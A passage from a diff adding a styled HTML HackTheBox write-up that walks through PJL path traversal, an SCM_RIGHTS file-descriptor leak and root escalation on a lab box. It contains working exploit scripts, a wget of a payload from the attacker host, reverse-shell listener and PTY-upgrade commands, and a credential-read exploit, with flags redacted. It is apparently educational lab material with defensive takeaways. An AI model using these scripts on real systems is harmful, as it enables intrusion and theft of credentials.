+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">exploit_user.py — runs on target as lp</span><div class="cbtns"><button class="copyall">COPY ALL</button><button class="dlpy" data-file="exploit_user.py">⬇ .PY</button></div><span class="badge">TARGET</span></div>
+<pre><code>#!/usr/bin/env python3
+# exploit_user.py -- PJL FSDOWNLOAD traversal -&gt; archivist authorized_keys
+import socket, os
+
+pub = open("/tmp/pwn_key.pub", "rb").read()
+if os.path.exists("/tmp/ak_backup"):             # preserve pre-existing keys
+    pub = open("/tmp/ak_backup", "rb").read().rstrip(b"\n") + b"\n" + pub
+
+name = b'0:/../.ssh/authorized_keys'             # .. escapes the printer root
+job  = (b'@PJL FSDOWNLOAD NAME="' + name +
+        b'" SIZE=' + str(len(pub)).encode() + b'\r\n')  # NAME before SIZE. always.
+
+s = socket.create_connection(("127.0.0.1", 9100))
+s.sendall(job + pub)
+print(s.recv(1024))                              # want b'OK\r\n'
+s.close()</code></pre>
+  </div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">write + verify — as lp</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>python3 /tmp/exploit_user.py</code><button class="copy">COPY</button></div>
+      <div class="out">b'OK\r\n'</div>
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL FSUPLOAD NAME="0:/../.ssh/authorized_keys"\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">(echoes back our ssh-rsa public key — write confirmed without touching the FS directly)</div>
+    </div>
+  </div>
+  <div class="gotcha"><b>⚠ GOTCHA — THE BIG ONE</b><br><code>FSDOWNLOAD</code> requires <code>NAME</code> <b>before</b> <code>SIZE</code>. Swapped order = silent <code>FILEERROR=1</code>, zero explanation. Header must end <code>\r\n</code> and <code>SIZE</code> must equal the exact byte count of the key blob. Byte-verified in the dry run.</div>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">ssh in — Kali (stop http.server first)</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>chmod 600 ./pwn_key</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>ssh -i ./pwn_key archivist@$TARGET</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">user flag — as archivist</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>cat /home/archivist/user.txt</code><button class="copy">COPY</button></div>
+      <div class="out"><span class="flag">🔒 REDACTED — SUBMIT YOUR HASH TO HTB</span></div>
+    </div>
+  </div>
+  <p class="rednote">Redaction policy: raw flag hashes never appear on this page — white blocks stand in for them. Same for the admin credential in 0x04.</p>
+</section>
+
+<!-- ============ 0x04 ============ -->
+<section id="s04" class="reveal" style="--ph:var(--red)">
+  <div class="shead"><span class="hex">0x04</span><h2>FD LEAK — SCM_RIGHTS</h2><span class="pill">CWE-200</span><span class="pill">CWE-668</span></div>
+  <p>Standard privesc checks are dead ends here — 30 seconds max, then pivot to IPC. A root daemon holds a privileged file open <em>forever</em> and mails the descriptor to whoever trips its watchdog.</p>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">hunt — as archivist</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>sudo -l 2&gt;/dev/null; find / -perm -4000 -type f 2&gt;/dev/null</code><button class="copy">COPY</button></div>
+      <div class="out">(nothing interesting — intended path is elsewhere)</div>
+      <div class="cmd"><span class="prompt">$</span><code>ps auxww | grep paper</code><button class="copy">COPY</button></div>
+      <div class="out">root  ...  /usr/bin/paperwork-daemon</div>
+      <div class="cmd"><span class="prompt">$</span><code>head -80 /usr/bin/paperwork-daemon</code><button class="copy">COPY</button></div>
+      <div class="out">(world-readable Python — audit it)</div>
+      <div class="cmd"><span class="prompt">$</span><code>ls -la /run/paperwork/mgmt.sock</code><button class="copy">COPY</button></div>
+      <div class="out">srw-rw---- 1 root archivist ... /run/paperwork/mgmt.sock   ← group 1000 = us</div>
+    </div>
+  </div>
+  <div class="codeblock target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">paperwork-daemon — the leak</span><div class="cbtns"><button class="copyall">COPY ALL</button></div><span class="badge">TARGET</span></div>
+<pre><code># at startup, as root:
+admin_fd = os.open("/etc/paperwork/admin_pins.conf", os.O_RDONLY)   # held forever
+
+# socket permissions:
+os.chmod(socket_path, 0o660); os.chown(socket_path, 0, 1000)        # archivist can connect
+
+# "forensic mode" on suspicious PJL in the log:
+evidence_bundle = array.array("i", [log_fd, admin_fd])
+conn.sendmsg([msg], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)])</code></pre>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br>Permissions are checked at <code>open()</code>, not at <code>read()</code>. Root opened the secret; <code>SCM_RIGHTS</code> ships the <em>open descriptor</em> across the Unix socket; our unprivileged process reads root's file through it. File descriptors carry authority — the daemon laundered its own privilege to us.</div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">pull receiver — as archivist</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>wget http://LHOST:8000/root.py -O /tmp/root.py</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="codeblock target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">root.py — trigger + catch</span><div class="cbtns"><button class="copyall">COPY ALL</button><button class="dlpy" data-file="root.py">⬇ .PY</button></div><span class="badge">TARGET</span></div>
+<pre><code>#!/usr/bin/env python3
+# root.py -- trip forensic mode, catch the SCM_RIGHTS fd bundle
+import socket, array, os, time
+
+t = socket.create_connection(("127.0.0.1", 9100))        # 1. trigger
+t.sendall(b'@PJL FSQUERY NAME="0:"\r\n')
+print("trigger:", t.recv(1024))
+t.close()
+time.sleep(0.5)
+
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)    # 2. receiver
+s.connect("/run/paperwork/mgmt.sock")
+fds = array.array("i")
+msg, anc, *_ = s.recvmsg(4096, socket.CMSG_SPACE(8 * fds.itemsize))
+for lvl, typ, data in anc:
+    if lvl == socket.SOL_SOCKET and typ == socket.SCM_RIGHTS:
+        usable = len(data) - (len(data) % fds.itemsize)
+        fds.frombytes(data[:usable])
+print("fds:", list(fds))
+for fd in fds:
+    print(os.pread(fd, 8192, 0).decode(errors="replace"))  # offset 0, ignore cursor</code></pre>
+  </div>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">catch the bundle — as archivist</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>python3 /tmp/root.py</code><button class="copy">COPY</button></div>
+      <div class="out">fds: [4, 5]
+...
+ADMIN_PASSWORD=<span class="flag">🔒 REDACTED</span></div>
+    </div>
+  </div>
+  <div class="gotcha"><b>⚠ GOTCHA</b><br><code>fds: []</code>? The watchdog wants a <em>fresh</em> trigger — rerun, or hold the receiver open and fire the <code>FSQUERY</code> printf from a second SSH session. And use <code>os.pread(fd, n, 0)</code>, never bare <code>read()</code>: the daemon's cursor may sit mid-file — the dry run proved a normal read truncates the credential.</div>
+</section>
+
+<!-- ============ 0x05 ============ -->
+<section id="s05" class="reveal" style="--ph:var(--red)">
+  <div class="shead"><span class="hex">0x05</span><h2>ROOT</h2></div>
+  <p>The leaked config is a local credential. One <code>su</code>, and the paperwork is complete.</p>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">su + flag — as archivist</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>su -</code><button class="copy">COPY</button></div>
+      <div class="out">Password: 🔒 (the leaked ADMIN_PASSWORD — stays in your terminal)</div>
+      <div class="cmd"><span class="prompt">$</span><code>id</code><button class="copy">COPY</button></div>
+      <div class="out">uid=0(root) gid=0(root) groups=0(root)</div>
+      <div class="cmd"><span class="prompt">$</span><code>cat /root/root.txt</code><button class="copy">COPY</button></div>
+      <div class="out"><span class="flag">🔒 REDACTED — SUBMIT YOUR HASH TO HTB</span></div>
+    </div>
+  </div>
+  <div class="why"><b>WHY IT WORKS</b><br>Three trust boundaries, three failures: network → shell (injection), printer root → filesystem (traversal), root daemon → unprivileged client (descriptor leak). No kernel exploits, no CVEs — just services trusting each other badly.</div>
+</section>
+
+<!-- ============ 0xE7 ============ -->
+<section id="sE7" class="reveal" style="--ph:var(--gold)">
+  <div class="shead"><span class="hex">0xE7</span><h2>DEBUG LOG</h2></div>
+  <p>Traps pre-logged from source review + sandbox dry-runs before live fire — which is why the run itself stayed clean. Exact strings you'll meet if you deviate:</p>
+  <div class="err"><span class="eid">E1</span> — plaintext shoved at the LPD port
+    <code class="str">(connection closes — recv() returns b'')</code>
+    <div class="fix"><b>FIX:</b> RFC 1179 framing is mandatory: <code>\x02</code>+queue → ACK, <code>\x02&lt;size&gt; cfA001\n</code> → ACK, control-file bytes → ACK. If it still stalls, append a data file (<code>\x03&lt;size&gt; dfA001\n</code> + bytes + <code>\x00</code>).</div>
+  </div>
+  <div class="err"><span class="eid">E2</span> — FSDOWNLOAD header order swapped
+    <code class="str">FILEERROR=1</code>
+    <div class="fix"><b>FIX:</b> <code>NAME</code> must precede <code>SIZE</code>, header ends <code>\r\n</code>, and <code>SIZE</code> = exact byte length of the payload. Silent failure — no other hint is ever given.</div>
+  </div>
+  <div class="err"><span class="eid">E3</span> — receiver connects, ancillary data empty
+    <code class="str">fds: []</code>
+    <div class="fix"><b>FIX:</b> forensic mode needs a fresh suspicious-PJL trigger per bundle. Re-fire <code>@PJL FSQUERY</code> right before connecting, or trigger from a second session while the receiver waits.</div>
+  </div>
+  <div class="err"><span class="eid">E4</span> — credential comes back chopped
+    <code class="str">ADMIN_PA</code>
+    <div class="fix"><b>FIX:</b> the daemon's fd cursor is mid-file. <code>os.pread(fd, 8192, 0)</code> reads at offset 0 regardless of the shared cursor — verified against a simulated <code>lseek(7)</code> in the dry run.</div>
+  </div>
+  <div class="err"><span class="eid">E5</span> — reverse shell lands but feels dead
+    <code class="str">bash: cannot set terminal process group (-1): Inappropriate ioctl for device
+bash: no job control in this shell</code>
+    <div class="fix"><b>FIX:</b> <code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code> → Ctrl+Z → <code>stty raw -echo; fg</code> → <code>export TERM=xterm</code>. Full PTY, tab-completion, sanity.</div>
+  </div>
+</section>
+
+<!-- ============ 0xOP ============ -->
+<section id="sOP" class="reveal" style="--ph:var(--green)">
+  <div class="shead"><span class="hex">0xOP</span><h2>OPSEC — CLEANUP</h2></div>
+  <p>Leave the box like you found it. Restore what you touched, kill what you spawned.</p>
+  <div class="term target">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">restore + scrub — target</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>printf '@PJL FSDELETE NAME="0:/../.ssh/authorized_keys"\r\n' | nc 127.0.0.1 9100</code><button class="copy">COPY</button></div>
+      <div class="out">(if keys pre-existed: rewrite /tmp/ak_backup contents via FSDOWNLOAD instead, preserving owner + perms)</div>
+      <div class="cmd"><span class="prompt">$</span><code>rm -f /tmp/exploit_user.py /tmp/root.py /tmp/pwn_key.pub /tmp/ak_backup</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="tbar"><span class="dots"><i></i><i></i><i></i></span><span class="ttitle">stand down — Kali</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="prompt">$</span><code>pkill -f "http.server 8000"; pkill -f "nc -nvlp 4444"</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="prompt">$</span><code>rm -f ./pwn_key ./pwn_key.pub</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="scope"><b>SCOPE REMINDER</b><br>Everything here ran against an <b>authorized HackTheBox lab instance</b> (ephemeral 10.129.x.x). No other host was touched. Techniques are published for education — run them only where you hold explicit authorization.</div>
+</section>
+
+<!-- ============ 0xFF ============ -->
+<section id="sFF" class="reveal" style="--ph:var(--gold)">
+  <div class="shead"><span class="hex">0xFF</span><h2>INTEL &amp; TAKEAWAYS</h2></div>
+  <table class="intel">
+    <tr><th>SURFACE</th><th>DETAIL</th><th>FAILURE</th></tr>
+    <tr><td><code>:1515</code> LPD</td><td>RFC 1179, J-field → <code>shell=True</code></td><td>CWE-78 command injection → <code>lp</code></td></tr>
+    <tr><td><code>127.0.0.1:9100</code> PJL</td><td>JetDirect, <code>_translate()</code> + <code>normpath</code></td><td>CWE-22 traversal → write as <code>archivist</code></td></tr>
+    <tr><td><code>/run/paperwork/mgmt.sock</code></td><td>root daemon, forensic mode</td><td>SCM_RIGHTS fd leak → root credential</td></tr>
+    <tr><td>Dead ends</td><td colspan="2">dirbusting · SUID/caps/cron/sudo · hunting private keys — all noise on this box</td></tr>
+  </table>
+  <ol class="take">
+    <li><code>shell=True</code> + attacker-controlled string = RCE, no matter how obscure the protocol wrapping it.</li>
+    <li>Protocol framing is not security. RFC 1179 from 1988 still carries 2026's favorite injection.</li>
+    <li><code>normpath()</code> sanitizes; it does not confine. Always verify the resolved path stays under the root (<code>realpath</code> + <code>commonpath</code>).</li>
+    <li>Custom parsers have grammar contracts — <code>NAME</code> before <code>SIZE</code>. Read the source; silent <code>FILEERROR=1</code> will eat hours otherwise.</li>
+    <li>File descriptors carry authority. <code>SCM_RIGHTS</code> can launder a root-opened secret straight to an unprivileged client — never pass secret-bearing fds across trust boundaries.</li>
+    <li><code>pread(fd, n, 0)</code> over <code>read()</code> on inherited descriptors: the shared cursor is not yours to trust.</li>
+    <li>The privesc checklist misses IPC. Enumerate Unix sockets (<code>find /run -type s</code>, <code>ss -x</code>) and read world-readable daemon code.</li>
+    <li>When a box hands you source code, that <em>is</em> the intended path. Audit before you brute-force.</li>
+  </ol>
+</section>
+
+</main>
+</div>
+
+<footer>
+  <p class="rednote">All flags and credentials on this page are redacted by design. This work was performed on an authorized lab instance.</p>
+<pre class="ascii" aria-hidden="true">
+ ██████╗  ██████╗
+██╔════╝ ██╔════╝
+██║  ███╗██║  ███╗
+██║   ██║██║   ██║
+╚██████╔╝╚██████╔╝
+ ╚═════╝  ╚═════╝
+</pre>
+  <p class="credit">WRITEUP BY C1PH3R5T0RM · AFFILIATED WITH SudoC4T</p>
+  <p class="signoff">STAY STEALTHY. STAY CURIOUS. 🏴</p>
+</footer>
+
+<div class="fx">
+  <div id="fxPanel" hidden>
+    <label>RAIN SPEED <input type="range" id="fxSpeed" min="0.2" max="3" step="0.1"></label>
+    <label>RAIN DENSITY <input type="range" id="fxDensity" min="0.3" max="2" step="0.1"></label>
+    <label>SCANLINES <input type="checkbox" id="fxScan"></label>
+    <label>FLICKER <input type="checkbox" id="fxFlick"></label>
+    <label>GLOW <input type="checkbox" id="fxGlow"></label>
+    <button id="fxReset">RESET DEFAULTS</button>
+  </div>
+  <button id="fxToggle" aria-expanded="false">⚙ FX CONSOLE</button>
+</div>
+<button id="btt" title="Back to top">▲ TOP</button>
+
+<script>
+(function(){
+"use strict";
+var $=function(s){return document.querySelector(s)},$$=function(s){return Array.prototype.slice.call(document.querySelectorAll(s))};
+var RM=window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+/* ---------- FX state (localStorage) ---------- */
+var FXKEY="c1ph3r5t0rm_paperwork_fx";
+var DEF={speed:1,density:1,scan:true,flick:true,glow:true};
+var fx=JSON.parse(JSON.stringify(DEF));
+try{var st=JSON.parse(localStorage.getItem(FXKEY)||"{}");for(var k in DEF)if(k in st)fx[k]=st[k];}catch(e){}
+function saveFx(){try{localStorage.setItem(FXKEY,JSON.stringify(fx));}catch(e){}}
+function applyFx(){
+  document.body.classList.toggle("no-scan",!fx.scan);
+  document.body.classList.toggle("no-flick",!fx.flick);
+  document.body.classList.toggle("no-glow",!fx.glow);
+  $("#fxSpeed").value=fx.speed;$("#fxDensity").value=fx.density;
+  $("#fxScan").checked=fx.scan;$("#fxFlick").checked=fx.flick;$("#fxGlow").checked=fx.glow;
+}
+
+/* ---------- matrix rain ---------- */
+var cv=$("#rain"),cx=cv.getContext("2d");
+var CH="01アカサタナハマヤラワ<>#$%&*+=?";
+var W,H,cols,drops,step,last=0;
+function sizeRain(){
+  W=cv.width=window.innerWidth;H=cv.height=window.innerHeight;
+  step=Math.max(8,Math.round(14/fx.density));
+  cols=Math.ceil(W/step);
+  drops=[];for(var i=0;i<cols;i++)drops.push(Math.random()*H/14);
+}
+sizeRain();window.addEventListener("resize",sizeRain);
+function frame(t){
+  requestAnimationFrame(frame);
+  if(t-last<50/fx.speed)return;last=t;
+  cx.fillStyle="rgba(5,8,7,0.14)";cx.fillRect(0,0,W,H);
+  cx.font="14px monospace";cx.fillStyle="rgba(57,255,20,0.75)";
+  for(var i=0;i<cols;i++){
+    var c=CH[Math.random()*CH.length|0],y=drops[i]*14;
+    cx.fillText(c,i*step,y);
+    if(y>H&&Math.random()>0.975)drops[i]=0;
+    drops[i]++;
+  }
+}
+if(RM){
+  cx.font="14px monospace";cx.fillStyle="rgba(57,255,20,0.10)";
+  for(var i=0;i<cols;i++)for(var j=0;j<H/14;j+=3)cx.fillText(CH[Math.random()*CH.length|0],i*step,j*14);
+}else requestAnimationFrame(frame);
+
+/* ---------- progress + pwn meter + back-to-top ---------- */
+var prog=$("#prog"),mfill=$("#mfill"),mstat=$("#mstat"),btt=$("#btt");
+function onScroll(){
+  var h=document.documentElement;
+  var pct=Math.min(100,Math.max(0,h.scrollTop/(h.scrollHeight-h.clientHeight)*100));
+  prog.style.width=pct+"%";mfill.style.width=pct+"%";
+  mstat.textContent=pct>=95?"ROOT ✔ FULL PWN":pct>=75?"PRIVESC // FD LEAK":pct>=55?"USER // archivist":pct>=35?"FOOTHOLD // lp":pct>=15?"RECON // 1515":"WIRE UP";
+  mfill.classList.toggle("rooted",pct>=95);
+  btt.classList.toggle("show",h.scrollTop>600);
+}
+window.addEventListener("scroll",function(){requestAnimationFrame(onScroll);},{passive:true});
+onScroll();
+btt.addEventListener("click",function(){window.scrollTo({top:0,behavior:RM?"auto":"smooth"});});
+
+/* ---------- scrollspy ---------- */
+var spy=new IntersectionObserver(function(es){
+  es.forEach(function(e){
+    if(e.isIntersecting){
+      var id="#"+e.target.id;
+      $$("[data-spy]").forEach(function(a){a.classList.toggle("active",a.getAttribute("href")===id);});
+    }
+  });
+},{rootMargin:"-40% 0px -55% 0px"});
+$$("main section").forEach(function(s){spy.observe(s);});
+
+/* ---------- scroll reveal ---------- */
+if(RM){$$(".reveal").forEach(function(el){el.classList.add("in");});}
+else{
+  var ro=new IntersectionObserver(function(es){
+    es.forEach(function(e){if(e.isIntersecting){e.target.classList.add("in");ro.unobserve(e.target);}});
+  },{threshold:0.1});
+  $$(".reveal").forEach(function(el){ro.observe(el);});
+}
+
+/* ---------- typewriter ---------- */
+var phrases=["LPD J-FIELD COMMAND INJECTION","HP JETDIRECT PATH TRAVERSAL","SCM_RIGHTS FILE DESCRIPTOR LEAK","lp → archivist → root","PRINTERS ARE COMPUTERS TOO"];
+var tw=$("#tw");
+if(RM){tw.textContent=phrases[0];}
+else{
+  var pi=0,ci=0,del=false;
+  (function tick(){
+    var p=phrases[pi];ci+=del?-1:1;tw.textContent=p.slice(0,ci);
+    var d=del?26:52;
+    if(!del&&ci===p.length){d=1500;del=true;}
+    else if(del&&ci===0){del=false;pi=(pi+1)%phrases.length;d=350;}
+    setTimeout(tick,d);
+  })();
+}
+
+/* ---------- clipboard + downloads ---------- */
+function copyText(t){
+  if(navigator.clipboard&&window.isSecureContext){
+    return navigator.clipboard.writeText(t).then(function(){return true;},function(){return fallback(t);});
+  }
+  return Promise.resolve(fallback(t));
+}
+function fallback(t){
+  try{
+    var ta=document.createElement("textarea");
+    ta.value=t;ta.setAttribute("readonly","");ta.style.cssText="position:fixed;left:-9999px";
+    document.body.appendChild(ta);ta.select();
+    var ok=document.execCommand("copy");ta.remove();return ok;
+  }catch(e){return false;}
+}
+function flash(btn,ok,label){
+  btn.textContent=ok?"COPIED":"FAILED";
+  btn.classList.add(ok?"ok":"bad");
+  setTimeout(function(){btn.textContent=label;btn.classList.remove("ok","bad");},1200);
+}
+$$(".copy").forEach(function(b){
+  b.addEventListener("click",function(){
+    var code=b.closest(".cmd").querySelector("code");
+    copyText(code.textContent).then(function(ok){flash(b,ok,"COPY");});
+  });
+});
+$$(".copyall").forEach(function(b){
+  b.addEventListener("click",function(){
+    var code=b.closest(".codeblock").querySelector("pre code");
+    copyText(code.textContent).then(function(ok){flash(b,ok,"COPY ALL");});
+  });
+});
+function dl(text,name,mime){
+  var u=URL.createObjectURL(new Blob([text],{type:mime}));
+  var a=document.createElement("a");a.href=u;a.download=name;document.body.appendChild(a);a.click();a.remove();
+  setTimeout(function(){URL.revokeObjectURL(u);},1500);
+}
+$$(".dlpy").forEach(function(b){
+  b.addEventListener("click",function(){
+    var code=b.closest(".codeblock").querySelector("pre code");
+    dl(code.textContent,b.getAttribute("data-file")||"exploit.py","text/x-python");
+  });
+});
+$("#dlHtml").addEventListener("click",function(){
+  dl("<!DOCTYPE html>\n"+document.documentElement.outerHTML,"paperwork-writeup-c1ph3r5t0rm.html","text/html");
+});
+
+/* ---------- FX console wiring ---------- */
+var fxT=$("#fxToggle"),fxP=$("#fxPanel");
+fxT.addEventListener("click",function(){
+  fxP.hidden=!fxP.hidden;fxT.setAttribute("aria-expanded",String(!fxP.hidden));
+});
+$("#fxSpeed").addEventListener("input",function(){fx.speed=parseFloat(this.value);saveFx();});
+$("#fxDensity").addEventListener("input",function(){fx.density=parseFloat(this.value);saveFx();sizeRain();});
+$("#fxScan").addEventListener("change",function(){fx.scan=this.checked;saveFx();applyFx();});
+$("#fxFlick").addEventListener("change",function(){fx.flick=this.checked;saveFx();applyFx();});
+$("#fxGlow").addEventListener("change",function(){fx.glow=this.checked;saveFx();applyFx();});
+$("#fxReset").addEventListener("click",function(){
+  fx=JSON.parse(JSON.stringify(DEF));saveFx();applyFx();sizeRain();
+});
+applyFx();
+})();
+</script>
+</body>
+</html>
